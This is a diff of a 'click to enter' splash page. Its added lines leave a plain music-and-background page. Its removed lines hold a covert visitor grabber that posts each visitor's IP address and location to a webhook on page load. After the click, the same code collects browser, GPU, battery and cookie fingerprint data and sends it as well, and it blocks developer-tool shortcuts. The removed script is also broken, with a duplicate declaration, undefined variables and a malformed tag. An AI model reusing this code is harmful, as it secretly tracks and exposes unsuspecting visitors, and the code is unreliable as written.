@@ -3,14 +3,14 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>melisa</title>
+<title>zyliex</title>
 <style>
   @font-face {
     font-family: 'Impact';
     src: local('Impact');
   }
 
-  :root{
+  :root {
     --pink: #ff0000ab;
     --pink-light: #ff0000;
     --pink-deep: #d10000;
@@ -18,54 +18,51 @@
     --bg-dark: #05010a;
   }
 
-  *{
-    margin:0;
-    padding:0;
-    box-sizing:border-box;
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
   }
 
-  html, body{
-    width:100%;
-    height:100%;
-    overflow:hidden;
-    background:var(--bg-dark);
-    font-family:'Impact', 'Arial Narrow Bold', sans-serif;
-    -webkit-user-select: none; /* Metin seçimini engeller */
-    -moz-user-select: none;
-    -ms-user-select: none;
+  html, body {
+    width: 100%;
+    height: 100%;
+    overflow: hidden;
+    background: var(--bg-dark);
+    font-family: 'Impact', 'Arial Narrow Bold', sans-serif;
     user-select: none;
   }
 
-  #bg{
-    position:fixed;
-    inset:0;
-    background-image:url('zyliex.gif');
-    background-size:cover;
-    background-position:center;
+  #bg {
+    position: fixed;
+    inset: 0;
+    background-image: url('zyliex.gif');
+    background-size: cover;
+    background-position: center;
     filter: blur(20px) brightness(0) saturate(1.4);
     transform: scale(1.12);
     transition: filter 2s ease, transform 2s ease;
-    z-index:1;
+    z-index: 1;
   }
 
-  #bg.revealed{
-    filter: blur(0px) brightness(0.4) saturate(1.5) contrast(1.15);
+  #bg.revealed {
+    filter: blur(0px) brightness(0.75) saturate(1.2) contrast(1.1);
     transform: scale(1.0);
   }
 
-  #overlay-dark{
-    position:fixed;
-    inset:0;
-    background: radial-gradient(circle at center, rgba(5,1,10,0.3) 0%, rgba(5,1,10,0.92) 100%);
-    z-index:2;
-    pointer-events:none;
+  #overlay-dark {
+    position: fixed;
+    inset: 0;
+    background: radial-gradient(circle at center, rgba(5,1,10,0.15) 0%, rgba(5,1,10,0.75) 100%);
+    z-index: 2;
+    pointer-events: none;
   }
 
-  #scanlines{
-    position:fixed;
-    inset:0;
-    z-index:8;
-    pointer-events:none;
+  #scanlines {
+    position: fixed;
+    inset: 0;
+    z-index: 8;
+    pointer-events: none;
     background: repeating-linear-gradient(
       to bottom,
       rgba(255,255,255,0.02) 0px,
@@ -74,47 +71,26 @@
       transparent 4px
     );
     mix-blend-mode: overlay;
-    opacity:0.5;
+    opacity: 0.5;
   }
 
-  #noise-flicker{
-    position:fixed;
-    inset:0;
-    z-index:9;
-    pointer-events:none;
-    background: rgba(255,0,90,0.03);
-    opacity:0;
-  }
-
-  @keyframes flicker{
-    0%, 92%, 100% { opacity: 0; }
-    93% { opacity: 0.25; }
-    94% { opacity: 0; }
-    96% { opacity: 0.15; }
-    97% { opacity: 0; }
-  }
-
-  #noise-flicker.active{
-    animation: flicker 5s infinite;
-  }
-
-  #click-screen{
-    position:fixed;
-    inset:0;
-    z-index:10;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    cursor:pointer;
+  #click-screen {
+    position: fixed;
+    inset: 0;
+    z-index: 10;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    cursor: pointer;
     transition: opacity 1.4s ease;
   }
 
-  #click-screen.hidden{
-    opacity:0;
-    pointer-events:none;
+  #click-screen.hidden {
+    opacity: 0;
+    pointer-events: none;
   }
 
-  #click-text{
+  #click-text {
     font-size: clamp(48px, 12vw, 130px);
     color: var(--pink-light);
     letter-spacing: 4px;
@@ -122,227 +98,45 @@
       0 0 10px var(--pink-glow),
       0 0 30px var(--pink-deep),
       0 0 70px var(--pink-deep);
-    animation: pulse 1.8s ease-in-out infinite, glitchText 6s infinite;
-    user-select:none;
-    position:relative;
+    animation: pulse 1.8s ease-in-out infinite;
   }
 
-  @keyframes pulse{
-    0%,100%{ transform:scale(1); opacity:1; }
-    50%{ transform:scale(1.08); opacity:0.7; }
+  @keyframes pulse {
+    0%, 100% { transform: scale(1); opacity: 1; }
+    50% { transform: scale(1.08); opacity: 0.7; }
   }
 
-  @keyframes glitchText{
-    0%, 94%, 100% { transform: translate(0,0) skew(0deg); filter: none; }
-    95% { transform: translate(-3px, 1px) skew(-2deg); filter: hue-rotate(30deg); }
-    96% { transform: translate(3px, -1px) skew(2deg); filter: hue-rotate(-20deg); }
-    97% { transform: translate(-2px, 0) skew(0deg); filter: none; }
-  }
-
-  #hint{
-    position:absolute;
+  #hint {
+    position: absolute;
     bottom: 8%;
-    width:100%;
-    text-align:center;
-    font-size:15px;
+    width: 100%;
+    text-align: center;
+    font-size: 15px;
     color: var(--pink);
-    letter-spacing:3px;
-    opacity:0.6;
+    letter-spacing: 3px;
+    opacity: 0.6;
     font-family: 'Courier New', monospace;
     animation: blinkHint 2.4s infinite;
     text-transform: uppercase;
   }
 
-  @keyframes blinkHint{
-    0%,100%{opacity:0.6;}
-    50%{opacity:0.1;}
+  @keyframes blinkHint {
+    0%, 100% { opacity: 0.6; }
+    50% { opacity: 0.1; }
   }
 
-  #info-wrap{
-    position:fixed;
-    inset:0;
-    z-index:5;
-    display:flex;
-    flex-direction:column;
-    align-items:center;
-    padding: 20px;
-  }
-
-  #info-title{
-    font-size: clamp(30px, 6vw, 52px);
-    color: var(--pink-light);
-    text-shadow: 0 0 15px var(--pink-glow), 0 0 40px var(--pink-deep);
-    letter-spacing:3px;
-    opacity:0;
-    transition: opacity 1.5s ease;
-    margin-top: 6vh;
-    margin-bottom: 24px;
-    text-align:center;
-    text-transform: uppercase;
-    flex-shrink:0;
-  }
-
-  #info-title.show{ opacity:1; }
-
-  #stream{
-    width:min(96%, 860px);
-    flex:1 1 auto;
-    position:relative;
-    overflow:hidden;
-    pointer-events:none;
-  }
-
-  #stream-inner{
-    position:absolute;
-    left:0;
-    right:0;
-    bottom:0;
-    display:flex;
-    flex-direction:column;
-    align-items:center;
-    font-family:'Courier New', Consolas, monospace;
-    transform-origin: bottom center;
-    transition: transform 0.5s cubic-bezier(.2,.8,.2,1);
-    will-change: transform;
-  }
-
-  .line{
-    opacity:0;
-    transform: translateY(70px) scale(0.94);
-    color: var(--pink-light);
-    text-shadow: 0 0 10px rgba(255,60,140,0.85), 0 0 4px #000;
-    text-align:center;
-    letter-spacing:1.5px;
-    animation: leakUp 0.85s cubic-bezier(.2,.8,.2,1) forwards;
-    padding: 6px 0;
-    line-height: 1.4;
-    white-space: nowrap;
-  }
-
-  .line b{
-    color: var(--pink);
-    font-weight:bold;
-    margin-right:8px;
-    text-shadow: 0 0 12px var(--pink-glow);
-  }
-
-  .line .val{
-    color: var(--pink-light);
-  }
-
-  .line.question b{
-    color: var(--pink-light);
-  }
-
-  @keyframes leakUp{
-    0%{ opacity:0; transform: translateY(70px) scale(0.9); }
-    70%{ opacity:1; transform: translateY(-4px) scale(1.02); }
-    100%{ opacity:1; transform: translateY(0) scale(1); }
-  }
-
-  #glow-line{
-    position:fixed;
-    top:0; left:0; right:0;
-    height:3px;
+  #glow-line {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    height: 3px;
     background: linear-gradient(90deg, transparent, var(--pink-deep), transparent);
     box-shadow: 0 0 25px var(--pink-glow);
-    z-index:6;
-    opacity:0;
+    z-index: 6;
+    opacity: 0;
     transition: opacity 1s ease;
   }
 
-  #glow-line.show{ opacity:1; }
-
-  #watching-eye{
-    position:fixed;
-    top:14px;
-    left:50%;
-    transform: translateX(-50%);
-    color: var(--pink-deep);
-    font-family:'Courier New', monospace;
-    font-size:13px;
-    letter-spacing:4px;
-    opacity:0;
-    z-index:7;
-    text-transform:uppercase;
-    text-shadow: 0 0 10px var(--pink-glow);
-    transition: opacity 2s ease;
-  }
-
-  #watching-eye.show{
-    opacity:0.8;
-    animation: creepBlink 3.5s infinite;
-  }
-
-  @keyframes creepBlink{
-    0%, 90%, 100% { opacity: 0.8; }
-    95% { opacity: 0.1; }
-  }
-
-  .eye{
-    position:fixed;
-    width:64px;
-    height:42px;
-    border-radius:50%;
-    background:
-      radial-gradient(ellipse at center, rgba(20,0,10,0.9) 0%, rgba(60,0,20,0.85) 55%, rgba(10,0,5,0.95) 100%);
-    box-shadow:
-      0 0 18px rgba(255,60,140,0.55),
-      0 0 40px rgba(209,0,88,0.4),
-      inset 0 0 12px rgba(255,95,162,0.5);
-    border: 1px solid rgba(255,150,190,0.35);
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    z-index:12;
-    pointer-events:none;
-    opacity:0;
-    transition: opacity 2s ease;
-    overflow:hidden;
-  }
-
-  .eye.show{
-    opacity:0.9;
-  }
-
-  .eye-left{  top:50%; left:1.5vw;  transform: translateY(-50%); }
-  .eye-right{ top:50%; right:1.5vw; transform: translateY(-50%); }
-  .eye-bl{    bottom:4vh; left:2.5vw; }
-  .eye-br{    bottom:4vh; right:2.5vw; }
-
-  .pupil{
-    width:14px;
-    height:26px;
-    border-radius:50%;
-    background: radial-gradient(circle at 50% 30%, #ff9dc7 0%, var(--pink-deep) 45%, #1a0008 100%);
-    box-shadow: 0 0 10px var(--pink-glow);
-    transform: translate(0,0);
-    transition: transform 0.08s linear;
-    position:relative;
-  }
-
-  .pupil::after{
-    content:'';
-    position:absolute;
-    left:50%;
-    top:50%;
-    width:2px;
-    height:16px;
-    background: rgba(5,0,2,0.9);
-    transform: translate(-50%,-50%);
-    border-radius:2px;
-  }
-
-  @keyframes eyeCreepBlink{
-    0%, 88%, 100% { transform: scaleY(1); }
-    90% { transform: scaleY(0.08); }
-    92% { transform: scaleY(1); }
-  }
-
-  .eye-left.show{ animation: eyeCreepBlink 4.5s infinite; }
-  .eye-right.show{ animation: eyeCreepBlink 4.5s infinite 0.4s; }
-  .eye-bl.show{ animation: eyeCreepBlink 4.5s infinite 0.9s; }
-  .eye-br.show{ animation: eyeCreepBlink 4.5s infinite 1.3s; }
+  #glow-line.show { opacity: 1; }
 </style>
 </head>
 <body>
@@ -350,325 +144,42 @@
   <div id="bg"></div>
   <div id="overlay-dark"></div>
   <div id="scanlines"></div>
-  <div id="noise-flicker"></div>
   <div id="glow-line"></div>
-  <div id="watching-eye">melisa/div>
-
-  <div class="eye eye-left"><div class="pupil"></div></div>
-  <div class="eye eye-right"><div class="pupil"></div></div>
-  <div class="eye eye-bl"><div class="pupil"></div></div>
-  <div class="eye eye-br"><div class="pupil"></div></div>
 
   <div id="click-screen">
     <div id="click-text">Click</div>
-    <div id="hint">// Zyliex_cs2_v4               //</div>
-  </div>
-
-  <div id="info-wrap">
-    <div id="info-title">bedava filistin </div>
-    <div id="stream"><div id="stream-inner"></div></div>
+    <div id="hint">// Zyliex //</div>
   </div>
 
   <audio id="song" src="zyliex.mp3" preload="auto" loop></audio>
 
 <script>
-  const WEB_HOOK_URL = "";
-  
   const clickScreen = document.getElementById('click-screen');
   const bg = document.getElementById('bg');
   const song = document.getElementById('song');
-  const stream = document.getElementById('stream');
-  const streamInner = document.getElementById('stream-inner');
-  const infoTitle = document.getElementById('info-title');
   const glowLine = document.getElementById('glow-line');
-  const noiseFlicker = document.getElementById('noise-flicker');
-  const watchingEye = document.getElementById('watching-eye');
-  const eyes = Array.from(document.querySelectorAll('.eye'));
 
   let started = false;
-  let lastSize = 26; 
-  let collectedData = {};
-  let userClicked = false;
 
-  async function notifyVisit() {
-    try {
-      const res = await fetch('https://ipapi.co/json/');
-      const data = await res.json();
-      
-      fetch(WEB_HOOK_URL, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({
-          content: "⚠️ **Yeni Ziyaretçi!** (Henüz tıklamadı)",
-          embeds: [{
-            title: "Ziyaret Bilgisi",
-            description: `**IP:** ${data.ip || "Bilinmiyor"}\n**Konum:** ${data.city || "?"}, ${data.country_name || "?"}\n**Durum:** Tıklanmadı`,
-            color: 16711680
-          }]
-        })
-      });
-    } catch(e) {}
-  }
-  notifyVisit();
-
-  function goFullscreen(){
-    const el = document.documentElement;
-    const req = el.requestFullscreen || el.webkitRequestFullscreen || el.mozRequestFullScreen || el.msRequestFullscreen;
-    if (req){
-      req.call(el).catch(() => {});
-    }
-  }
-
-  function updateEyes(clientX, clientY){
-    eyes.forEach(eye => {
-      const rect = eye.getBoundingClientRect();
-      const cx = rect.left + rect.width / 2;
-      const cy = rect.top + rect.height / 2;
-      const dx = clientX - cx;
-      const dy = clientY - cy;
-      const angle = Math.atan2(dy, dx);
-      const maxDist = 10;
-      const px = Math.cos(angle) * maxDist;
-      const py = Math.sin(angle) * maxDist * 0.55;
-      const pupil = eye.querySelector('.pupil');
-      pupil.style.transform = `translate(${px}px, ${py}px)`;
-    });
-  }
-
-  window.addEventListener('mousemove', (e) => updateEyes(e.clientX, e.clientY));
-  window.addEventListener('touchmove', (e) => {
-    if (e.touches && e.touches[0]){
-      updateEyes(e.touches[0].clientX, e.touches[0].clientY);
-    }
-  }, { passive:true });
-
-  // 2. Kullanıcı tıkladığında detayları gönder
   clickScreen.addEventListener('click', () => {
     if (started) return;
     started = true;
-    userClicked = true;
-
-    goFullscreen();
 
     clickScreen.classList.add('hidden');
     bg.classList.add('revealed');
     glowLine.classList.add('show');
-    noiseFlicker.classList.add('active');
-    eyes.forEach(eye => eye.classList.add('show'));
 
     song.volume = 0;
-    song.play().catch(()=>{});
+    song.play().catch(() => {});
     let vol = 0;
     const fade = setInterval(() => {
       vol += 0.04;
-      if (vol >= 0.85){ vol = 0.85; clearInterval(fade); }
+      if (vol >= 0.85) {
+        vol = 0.85;
+        clearInterval(fade);
+      }
       song.volume = vol;
     }, 100);
-
-    setTimeout(() => {
-      infoTitle.classList.add('show');
-      watchingEye.classList.add('show');
-      revealInfo();
-    }, 600);
-  });
-
-  function nextSize(){
-    const delta = (Math.random() * 7) - 3.5;
-    lastSize = Math.min(34, Math.max(16, lastSize + delta));
-    return lastSize;
-  }
-
-  function fitToContainer(){
-    streamInner.style.transform = 'scale(1)';
-    const naturalHeight = streamInner.scrollHeight;
-    const availableHeight = stream.clientHeight;
-
-    if (naturalHeight <= 0) return;
-
-    let scale = availableHeight / naturalHeight;
-    scale = Math.min(1.7, Math.max(0.32, scale));
-    streamInner.style.transform = `scale(${scale})`;
-  }
-
-  const SCRAMBLE_CHARS = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789!@#$%&*<>{}[]/\\-_=+?~";
-
-  function scrambleReveal(el, finalText){
-    const text = String(finalText);
-    const len = text.length;
-    if (len === 0){ el.textContent = ''; return; }
-
-    const totalFrames = 16;       
-    const scrambleFrames = 6;     
-    let frame = 0;
-
-    const timer = setInterval(() => {
-      let out = '';
-      for (let i = 0; i < len; i++){
-        const ch = text[i];
-        if (ch === ' '){ out += ' '; continue; }
-
-        const revealAt = scrambleFrames + Math.floor((i / len) * (totalFrames - scrambleFrames));
-
-        if (frame >= revealAt){
-          out += ch;
-        } else {
-          out += SCRAMBLE_CHARS[Math.floor(Math.random() * SCRAMBLE_CHARS.length)];
-        }
-      }
-      el.textContent = out;
-      frame++;
-
-      if (frame > totalFrames){
-        el.textContent = text;
-        clearInterval(timer);
-        fitToContainer();
-      }
-    }, 26); 
-  }
-
-  function addLine(label, value, delay, extraClass){
-    collectedData[label] = value;
-
-    setTimeout(() => {
-      const div = document.createElement('div');
-      div.className = 'line' + (extraClass ? ' ' + extraClass : '');
-      div.style.fontSize = `${nextSize().toFixed(1)}px`;
-
-      const labelEl = document.createElement('b');
-      labelEl.textContent = label + ':';
-
-      const valueEl = document.createElement('span');
-      valueEl.className = 'val';
-
-      div.appendChild(labelEl);
-      div.appendChild(document.createTextNode(' '));
-      div.appendChild(valueEl);
-
-      streamInner.appendChild(div);
-      fitToContainer();
-
-      scrambleReveal(valueEl, value);
-    }, delay);
-  }
-
-  window.addEventListener('resize', fitToContainer);
-
-  function jitter(base, spread){
-    return base + Math.floor(Math.random() * spread);
-  }
-
-  function sendFinalToWebhook() {
-    collectedData["TIKLAMA DURUMU"] = userClicked ? "KULLANICI TIKLADI!" : "Tıklanmadı";
-    
-    const descriptionLines = Object.entries(collectedData).map(([k, v]) => `**${k}:** ${v}`).join('\n');
-
-    const payload = {
-      content: "✅ **Kullanıcı etkileşime geçti ve veriler toplandı!**",
-      embeds: [{
-        title: "Detaylı Bilgiler",
-        description: descriptionLines.length > 4000 ? descriptionLines.substring(0, 4000) + "..." : descriptionLines,
-        color: 65280
-      }]
-    };
-
-    fetch(WEB_HOOK_URL, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
-    }).catch(err => {});
-  }
-
-  async function revealInfo(){
-    let t = 150;
-
-    const facts = [
-      ["BROWSER", ua],
-      ["PLATFORM", platform],
-      ["LANGUAGE", lang],
-      ["LANGUAGES", langs],
-      ["REFERRER", referrer],
-      ["CPU THREADS", cores],
-      ["MEMORY (approx)", mem],
-      ["SCREEN", screenRes],
-      ["WINDOW SIZE", windowRes],
-      ["PIXEL RATIO", pixelRatio],
-      ["ORIENTATION", orientation],
-      ["TOUCH SUPPORT", touch],
-      ["TIMEZONE OFFSET", `UTC${tzOffset >= 0 ? '+' : ''}${tzOffset}`],
-      ["COOKIES", cookies],
-      ["COOKIE COUNT", cookieCount],
-      ["DO NOT TRACK", dnt],
-      ["ONLINE STATUS", online],
-      ["CONNECTION TYPE", connType],
-      ["DOWNLINK", connDown],
-      ["ROUND TRIP TIME", connRtt],
-      ["HISTORY LENGTH", histLen],
-      ["TAB VISIBILITY", visibility],
-      ["SERVICE WORKER", swSupport],
-      ["LOCAL STORAGE", storageSupport],
-      ["PDF VIEWER", pdfViewer],
-      ["LOCAL TIME", now],
-    ];
-
-    let t = startDelay;
-    facts.forEach(([label, value]) => {
-      t = jitter(t, 110) + 140;
-      addLine(label, value, t);
-    });
-
-    try{
-      const canvas = document.createElement('canvas');
-      const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-      const dbgInfo = gl.getExtension('WEBGL_debug_renderer_info');
-      const renderer = gl.getParameter(dbgInfo.UNMASKED_RENDERER_WEBGL);
-      const vendor = gl.getParameter(dbgInfo.UNMASKED_VENDOR_WEBGL);
-      t = jitter(t, 140) + 170;
-      addLine("GPU VENDOR", vendor, t);
-      t = jitter(t, 140) + 170;
-      addLine("GPU RENDERER", renderer, t);
-    }catch(e){
-      t = jitter(t, 140) + 170;
-      addLine("GPU", "could not be read", t);
-    }
-
-    try{
-      const AudioCtx = window.AudioContext || window.webkitAudioContext;
-      const actx = new AudioCtx();
-      t = jitter(t, 140) + 170;
-      addLine("AUDIO SAMPLE RATE", `${actx.sampleRate} Hz`, t);
-      actx.close && actx.close();
-    }catch(e){}
-
-    if (navigator.getBattery){
-      try{
-        const battery = await navigator.getBattery();
-        t = jitter(t, 140) + 170;
-        addLine("BATTERY", `${Math.round(battery.level*100)}% ${battery.charging ? "(charging)" : ""}`, t);
-      }catch(e){}
-    }
-
-    t = jitter(t, 200) + 250;
-    addLine("STATUS", "ez", t);
-
-    setTimeout(sendFinalToWebhook, 1000);
-  }
-</script>
-
-<!-- Sağ Tık ve Geliştirici Kısayolları Engeli -->
-<script>
-  document.addEventListener('contextmenu', function(e) {
-    e.preventDefault();
-  });
-
-  document.addEventListener('keydown', function(e) {
-    if (
-      e.key === 'F12' || 
-      (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) || 
-      (e.ctrlKey && e.key === 'U')
-    ) {
-      e.preventDefault();
-      return false;
-    }
   });
 </script>
 
